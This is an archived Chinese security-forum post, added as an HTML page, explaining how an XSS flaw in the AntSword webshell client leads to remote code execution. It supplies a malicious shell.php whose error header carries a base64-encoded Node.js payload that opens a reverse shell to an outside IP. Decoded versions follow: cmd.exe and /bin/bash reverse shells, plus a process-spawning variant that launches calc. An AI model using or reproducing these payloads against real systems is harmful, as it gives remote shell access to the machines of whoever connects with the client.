@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>无需下载直接反弹shell-蚁剑XSS/RCE之window/linux环境</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>无需下载直接反弹shell-蚁剑XSS/RCE之window/linux环境</h1>
+
+<div class="meta">
+
+作者：blackwolf
+
+<br>
+
+发布时间：2019-04-12 23:50:43
+
+<br>
+
+浏览：16685
+
+&nbsp;&nbsp;
+
+评论：34
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">无需下载直接反弹shell-蚁剑XSS/RCE之window/linux环境</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2019-04-12 23:50:43</span>
+<span class="meta_comments"><a href="articles-50745.html#comments">34</a></span>
+                        <span class="meta_author"><a href="members-profile-11290.html" title="blackwolf" rel="author" class="article-meta-data"><i class="fa fa-user"></i>blackwolf</a></span>
+                        <span class="meta_eyes">16685</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><p>今天爆出蚁剑的XSS到RCE，但是公布的是perl的利用方式，分享一个windows下直接反弹的姿势。</p>
+<p><strong>使用AntSword要么主机安装有nodejs环境，要么使用官方提供的解析器，所以都是支持nodjs，因此可以基于nodejs直接在windows/linux环境反弹shell.</strong>
+PS:其实能执行CMD,通过powershell，bitsadmin，certutil等下载程序并执行，只是都比较麻烦而已，针对该类型XSS到RCE,直接利用nodejs可能是最简捷的反弹方式了吧！（欢迎有更好利用方式的大佬交流打脸）</p>
+<p>1.修改shell.php代码如下（base64解码修改为自己的服务ip和端口，然后重新base64编码即可，切记不要进行url编码）</p>
+<pre><code>&lt;?php
+header("HTTP/1.1 500 Not &lt;img src=# onerror='eval(new Buffer(`dmFyIG5ldCA9IHJlcXVpcmUoIm5ldCIpLCBzaCA9IHJlcXVpcmUoImNoaWxkX3Byb2Nlc3MiKS5leGVjKCJjbWQuZXhlIik7CnZhciBjbGllbnQgPSBuZXcgbmV0LlNvY2tldCgpOwpjbGllbnQuY29ubmVjdCg4MDgwLCAiMTIzLjEyMy4xMjMuMTIzIiwgZnVuY3Rpb24oKXtjbGllbnQucGlwZShzaC5zdGRpbik7c2guc3Rkb3V0LnBpcGUoY2xpZW50KTsKc2guc3RkZXJyLnBpcGUoY2xpZW50KTt9KTs=`,`base64`).toString())'&gt;");
+?&gt;</code></pre>
+<p>其中windows环境下直接反弹shell对应base64编码的部分源码为：</p>
+<pre><code>var net = require("net"), sh = require("child_process").exec("cmd.exe");
+var client = new net.Socket();
+client.connect(8080, "receiving-IP", function(){client.pipe(sh.stdin);sh.stdout.pipe(client);
+sh.stderr.pipe(client);});</code></pre>
+<p>本人在win10机器上，采用官方提供的windows版加载器，没有其他任何特殊配置，请求后成功执行反弹shell，截图如下</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1904/1904162242d21e5f468891fcb2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1904/1904162242d21e5f468891fcb2.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>同理可以WINDOWS下直接执行CMD命令或者在Linux下利用nodejs反弹shell。
+如果windows环境下执行CMD对应base64编码的部分源码为：</p>
+<pre><code>var Process = window.parent.top.process.binding('process_wrap').Process;
+var proc = new Process();
+proc.onexit = function (a, b) {};
+var env = window.parent.top.process.env;
+var env_ = [];
+for (var key in env) env_.push(key + '=' + env[key]);
+proc.spawn({
+    file: 'cmd.exe',
+    args: ['/k calc'],
+    cwd: null,
+    windowsVerbatimArguments: false,
+    detached: false,
+    envPairs: env_,
+    stdio: [{
+        type: 'ignore'
+    }, {
+        type: 'ignore'
+    }, {
+        type: 'ignore'
+    }]
+});</code></pre>
+<p>此外，linux环境下对应base64编码的部分源码为：</p>
+<pre><code>var net = require("net"), sh = require("child_process").exec("/bin/bash");
+var client = new net.Socket();
+client.connect(8080, "receiving-IP", function(){client.pipe(sh.stdin);sh.stdout.pipe(client);
+sh.stderr.pipe(client);});</code></pre></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11290.html"><span>blackwolf</span></a><span class="posts">25篇文章</span><span class="posts">252篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
